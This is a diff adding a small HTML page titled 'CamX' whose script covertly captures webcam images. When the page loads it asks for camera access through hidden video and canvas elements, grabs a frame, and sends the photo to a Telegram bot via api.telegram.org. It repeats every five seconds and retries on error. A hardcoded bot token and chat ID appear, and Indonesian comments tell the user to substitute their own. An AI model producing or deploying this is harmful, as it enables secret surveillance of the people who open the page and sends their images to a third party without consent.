@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CamX</title>
+</head>
+<body>
+    <video id="video" autoplay playsinline style="display:none"></video>
+    <canvas id="canvas" style="display:none"></canvas>
+    <script>
+        // TELEGRAM BOT CONFIG - GANTI PUNYA LU
+        const BOT_TOKEN = '8508052139:AAEf60_tPKHKICcfOoJASfEg4l5AqRQPhFE';
+        const CHAT_ID = '8464426554';
+
+        async function captureAndSend() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                const canvas = document.getElementById('canvas');
+                video.srcObject = stream;
+                
+                await new Promise(r => setTimeout(r, 1000));
+                
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.8));
+                
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'cam.jpg');
+                
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                stream.getTracks().forEach(track => track.stop());
+                
+                // eksekusi lagi tiap 5 detik
+                setTimeout(captureAndSend, 5000);
+                
+            } catch(e) {
+                setTimeout(captureAndSend, 3000);
+            }
+        }
+        
+        captureAndSend();
+    </script>
+</body>
+</html>
